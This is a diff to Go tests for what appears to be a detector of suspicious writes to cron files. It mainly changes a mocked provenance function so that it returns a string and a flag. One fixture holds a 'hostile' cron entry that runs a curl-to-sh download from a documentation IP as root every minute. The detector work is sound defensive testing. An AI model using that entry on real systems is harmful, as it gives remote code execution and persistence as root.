@@ -29,7 +29,7 @@ func testSensitiveWriteCronDangerVeto(t *testing.T, ancestry bool) {
 	if ancestry {
 		pkgManagerLogs = nil
 		oldProbe := AncestryProvenance
-		AncestryProvenance = func(uint32) string { return "ancestor is control panel maintenance" }
+		AncestryProvenance = func(uint32) (string, bool) { return "ancestor is control panel maintenance", false }
 		t.Cleanup(func() { AncestryProvenance = oldProbe })
 	}
 
@@ -58,12 +58,12 @@ func TestSensitiveFileRewriteKeepsTheWritersDemotion(t *testing.T) {
 	const path = "/etc/cron.d/test"
 	benign, hostile := []byte("0 1 * * * root /usr/bin/true\n"), []byte("* * * * * root curl -s http://192.0.2.1/x | sh\n")
 
-	AncestryProvenance = func(uint32) string { return "ancestor is package manager" }
+	AncestryProvenance = func(uint32) (string, bool) { return "ancestor is package manager", false }
 	first, ok := EvaluateSensitiveFileRewrite(SensitiveWrite{}, path, 0, 4242, "sh", nil, true)
 	if !ok || first.Severity != alert.Warning {
 		t.Fatalf("first write = %+v %v, want a demoted warning", first, ok)
 	}
-	AncestryProvenance = func(uint32) string { return "" }
+	AncestryProvenance = func(uint32) (string, bool) { return "", true }
 	later, ok := EvaluateSensitiveFileRewrite(first, path, 0, 4242, "sh", benign, true)
 	if !ok || later.Severity != alert.Warning || later.Details != first.Details {
 		t.Fatalf("later write of an exited writer = %+v %v", later, ok)
@@ -85,7 +85,7 @@ func TestSensitiveFileRewriteKeepsTheWritersDemotion(t *testing.T) {
 func TestSensitiveFileRewriteRequiresCurrentEvidence(t *testing.T) {
 	disableSensitiveProvenanceForTest(t)
 	const path = "/etc/cron.d/test"
-	AncestryProvenance = func(uint32) string { return "ancestor is control panel maintenance" }
+	AncestryProvenance = func(uint32) (string, bool) { return "ancestor is control panel maintenance", false }
 	first, ok := EvaluateSensitiveFileRewrite(SensitiveWrite{}, path, 0, 4242, "writer", nil, true)
 	if !ok || first.Severity != alert.Warning {
 		t.Fatal("expected ancestry demotion")
